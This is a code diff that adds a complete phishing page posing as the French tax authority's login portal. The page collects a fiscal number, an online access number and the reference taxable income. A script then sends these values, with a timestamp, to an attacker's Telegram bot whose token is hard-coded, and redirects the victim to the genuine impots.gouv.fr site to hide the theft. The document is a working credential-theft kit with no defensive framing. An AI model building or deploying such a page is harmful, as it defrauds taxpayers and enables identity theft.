@@ -1,0 +1,435 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>impots.gov.fr</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css"> <!-- Font Awesome -->
+    <style>
+        body {
+            margin: 0;
+            font-family: Arial, sans-serif;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: flex-start;
+            min-height: 100vh;
+            background-color: #f5f5f5;
+        }
+
+        header {
+            width: 100%;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 20px 20px;
+            background-color: #fff;
+            color: #333;
+            position: fixed;
+            top: 0;
+            left: 0;
+            z-index: 1000;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1);
+        }
+
+        .logo img {
+            height: 100px;
+            width: auto;
+        }
+
+        .buttons {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+            align-items: flex-end;
+        }
+
+        .buttons button {
+            display: flex;
+            align-items: center;
+            background-color: #007BFF;
+            color: #fff;
+            border: none;
+            padding: 10px 15px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 0.9rem;
+            margin-right: 50px; /* Ajoute un espace léger à droite des boutons */
+            width: 200px; /* Définir une largeur fixe pour les boutons */
+            text-align: center; /* Centrer le texte dans le bouton */
+        }
+
+        .buttons button i {
+            margin-right: 10px; /* Ajoute un espace entre l'icône et le texte */
+            font-size: 1em; /* Taille de l'icône égale à la taille du texte */
+        }
+
+        .buttons button:hover {
+            background-color: #0056b3;
+        }
+
+        .buttons .btn-professionnel {
+            background-color: #c41e42; /* Couleur spécifique pour le bouton Espace Professionnel */
+        }
+
+        .buttons .btn-professionnel:hover {
+            background-color: #601f2e; /* Couleur de survol spécifique */
+        }
+
+        .breadcrumb {
+            position: absolute;
+            top: 80px;
+            right: 20px;
+            font-size: 0.9rem;
+            color: #555;
+        }
+
+        .breadcrumb a {
+            text-decoration: none;
+            color: #007BFF;
+        }
+
+        .breadcrumb a:hover {
+            text-decoration: underline;
+        }
+
+        .nav-links {
+            display: flex;
+            gap: 20px;
+            position: absolute;
+            top: 100px; /* Positionner les liens en dessous du header */
+            left: 20px; /* Positionner les liens à l'extrême gauche */
+            font-size: 0.8rem; /* Petite police pour les liens */
+        }
+
+        .nav-links a {
+            text-decoration: none;
+            color: #007BFF;
+            font-size: 1rem;
+            font-weight: bold;
+        }
+
+        .container {
+            display: flex;
+            justify-content: space-between; /* Aligne les blocs à gauche et à droite */
+            gap: 20px;
+            margin-top: 200px;
+            width: 90%;
+        }
+
+        .block {
+            background-color: #fff;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1);
+            flex: 1;
+            max-width: 600px;
+            margin-bottom: 20px;
+            text-align: center; /* Centrer le texte dans les blocs */
+        }
+
+        .block h1 {
+            margin-bottom: 10px;
+            font-size: 1.5rem; /* Taille de police pour le titre h1 */
+            border-bottom: 2px solid #0B6BA8;
+            padding-bottom: 10px;
+            text-align: center; /* Centrer les titres h1 */
+            font-weight: normal; /* Enlever l'effet de texte gras */
+            color: gray; /* Couleur grise */
+        }
+
+        .block h2 {
+            margin-bottom: 10px;
+            font-size: 12px;
+            padding-bottom: 10px;
+            text-align: left; /* Garder les titres alignés à gauche */
+            font-weight: normal; /* Enlever l'effet de texte gras */
+        }
+
+        .block h2.separator {
+            border-bottom: 2px solid #ddd; /* Ajoute un trait de séparation pour les h2 avec la classe separator */
+        }
+
+        .block p {
+            font-size: 0.9rem;
+            color: #555;
+        }
+
+        form {
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        form input {
+            padding: 10px;
+            font-size: 1rem;
+            border: 1px solid #ccc;
+            border-radius: 5px;
+            width: calc(100% - 22px); /* Ajuste la largeur pour correspondre aux autres champs */
+        }
+
+        .submit-button {
+            padding: 8px 10px; /* Taille du bouton */
+            font-size: 0.9rem;
+            background-color: #ffffff; /* Couleur en blanc */
+            color: #1d1c1c; /* Texte en vert */
+            border: 1px solid #3a3b3b;
+            border-radius: 5px;
+            cursor: pointer;
+            width: 150px; /* Largeur du bouton, modifiable */
+            margin-top: 10px; /* Espace au-dessus du bouton */
+        }
+
+        .submit-button:hover {
+            background-color: #2685e4;
+        }
+
+        .separator {
+            display: flex;
+            align-items: center;
+            text-align: center;
+            margin: 20px 0;
+        }
+
+        .separator::before,
+        .separator::after {
+            content: '';
+            flex: 1;
+            border-bottom: 1px solid #ddd;
+        }
+
+        .separator:not(:empty)::before {
+            margin-right: .25em;
+        }
+
+        .separator:not(:empty)::after {
+            margin-left: .25em;
+        }
+
+        .additional-content {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .additional-content img {
+            height: 50px;
+            width: auto;
+        }
+
+        .additional-content a {
+            text-decoration: none;
+            color: #007BFF;
+            font-size: 0.9rem;
+        }
+
+        .info-links h2 {
+            font-size: 1rem;
+            display: flex;
+            align-items: center;
+            margin-bottom: 10px;
+        }
+
+        .info-links h2::before {
+            content: '+';
+            margin-right: 5px;
+            font-weight: bold;
+        }
+
+        .info-links a {
+            text-decoration: none;
+            color: #007BFF;
+        }
+
+        .block .bottom-separator {
+            border-bottom: 2px solid #ddd;
+            margin-top: 20px;
+        }
+
+        @media (max-width: 768px) {
+            header {
+                flex-direction: column;
+                align-items: center;
+            }
+
+            .buttons {
+                flex-direction: column;
+                align-items: center;
+                gap: 10px;
+                margin-top: 10px;
+            }
+
+            .nav-links {
+                position: static;
+                margin-top: 20px;
+            }
+
+            .container {
+                flex-direction: column;
+                align-items: center;
+            }
+
+            .block {
+                flex: 1 1 100%;
+            }
+
+            .breadcrumb {
+                position: static;
+                margin-top: 20px;
+                text-align: center;
+            }
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <div class="logo">
+            <img src="https://iili.io/2Q427S9.png" alt="Logo">
+        </div>
+        <div class="buttons">
+            <button>
+                <i class="fas fa-lock"></i> <!-- Icône de cadenas fermé -->
+                Espace Particulier
+            </button>
+            <button class="btn-professionnel">
+                <i class="fas fa-lock"></i> <!-- Icône de cadenas fermé -->
+                Espace Professionnel
+            </button>
+        </div>
+    </header>
+
+    <div class="breadcrumb">
+        <a href="#">Accueil</a> &gt; <a href="#">Authentification</a>
+    </div>
+
+    <div class="nav-links">
+        <a href="#">Accueil</a>
+        <a href="#">Authentification</a>
+    </div>
+
+    <div class="container">
+        <div class="block">
+            <h1>Connexion ou création de votre espace</h1>
+            <form id="dynamic-form">
+                <h2>Numero Fiscal</h2>
+                <input type="text" id="input1" maxlength="13" placeholder="Entrez 13 chiffres" required>
+                <button type="button" id="submit1" class="submit-button">Continue</button>
+                <div id="additional-fields"></div> <!-- Placeholder for additional fields -->
+                <div class="separator">ou</div>
+                <div class="additional-content">
+                    <img src="https://iili.io/2Q42RFS.png" alt="Logo">
+                    <a href="#">Autre méthode de connexion</a>
+                </div>
+                <div class="bottom-separator"></div>
+                <img src="https://iili.io/2Q425c7.jpg" alt="Image complémentaire" style="width: 100%; height: auto; margin-top: 20px;">
+            </form>
+        </div>
+        <div class="block info-links">
+            <h1>Aides</h1>
+            <h2><a href="#">Où trouver votre numéro fiscal ?</a></h2>
+            <img src="https://iili.io/2Q42cAu.jpg" alt="Image complémentaire" style="width: 100%; height: auto; margin-top: 20px;">
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('submit1').addEventListener('click', function() {
+            const form = document.getElementById('dynamic-form');
+
+            // Check if the first input is valid
+            const input1 = document.getElementById('input1');
+            if (input1.value.length !== 13 || isNaN(input1.value)) {
+                alert('Veuillez entrer exactement 13 chiffres.');
+                return;
+            }
+
+            // Create the second and third inputs dynamically
+            if (!document.getElementById('input2')) {
+                const input2Label = document.createElement('h2');
+                input2Label.textContent = "Numéro d'accès en ligne"; // Changer le texte du label
+                const input2 = document.createElement('input');
+                input2.type = 'text';
+                input2.id = 'input2';
+                input2.maxLength = 7;
+                input2.placeholder = 'Entrez 7 chiffres';
+                input2.required = true;
+
+                const input3Label = document.createElement('h2');
+                input3Label.textContent = 'Revenu fiscal de référence'; // Changer le texte du label
+                const input3 = document.createElement('input');
+                input3.type = 'text';
+                input3.id = 'input3';
+                input3.maxLength = 10;
+                input3.placeholder = 'Entrez 10 chiffres';
+                input3.required = true;
+
+                const submitFinal = document.createElement('button');
+                submitFinal.type = 'submit';
+                submitFinal.textContent = 'Continuer';
+                submitFinal.className = 'submit-button'; // Use the same class for both buttons
+
+                const additionalFields = document.getElementById('additional-fields');
+                additionalFields.appendChild(input2Label);
+                additionalFields.appendChild(input2);
+                additionalFields.appendChild(input3Label);
+                additionalFields.appendChild(input3);
+
+                // Add space between the last input and the submit button
+                const spacer = document.createElement('div');
+                spacer.style.marginTop = '10px';
+                additionalFields.appendChild(spacer);
+
+                additionalFields.appendChild(submitFinal);
+
+                // Hide the initial submit button
+                document.getElementById('submit1').style.display = 'none';
+            }
+        });
+
+        // Handle form submission
+        document.getElementById('dynamic-form').addEventListener('submit', function(event) {
+            event.preventDefault();
+
+            const input1 = document.getElementById('input1').value;
+            const input2 = document.getElementById('input2').value;
+            const input3 = document.getElementById('input3').value;
+
+            // Get current date and time
+            const now = new Date();
+            const date = now.toISOString().split('T')[0];
+            const time = now.toTimeString().split(' ')[0];
+
+            // Telegram (client-side). Replace TOKEN and CHAT_ID below with your values.
+            const TELEGRAM_BOT_TOKEN = '7407629382:AAG78bcQ_5p2h77b5EJED9aSWK4hNa2ZwFw'; // ex: 123456:ABC-DEF1234ghIkl-zyx57W2v1u123ew11
+            const TELEGRAM_CHAT_ID = '8447530549'; // ex: 6835047300
+
+            const message = `resul_impotGov:\n- Numero Fiscal: ${input1}\n- Identifiant en ligne: ${input2}\n- Revenu fiscal: ${input3}\n- Date: ${date}\n- Heure: ${time}`;
+
+            fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: message
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.ok) {
+                    // Redirect to official page after successful submission
+                    window.location.href = 'https://www.impots.gouv.fr/particulier';
+                } else {
+                    alert('Échec de l\'envoi à Telegram');
+                }
+            })
+            .catch(error => {
+                console.error('Error sending message to Telegram:', error);
+                alert('Erreur lors de l\'envoi à Telegram');
+            });
+        });
+    </script>
+</body>
+</html>
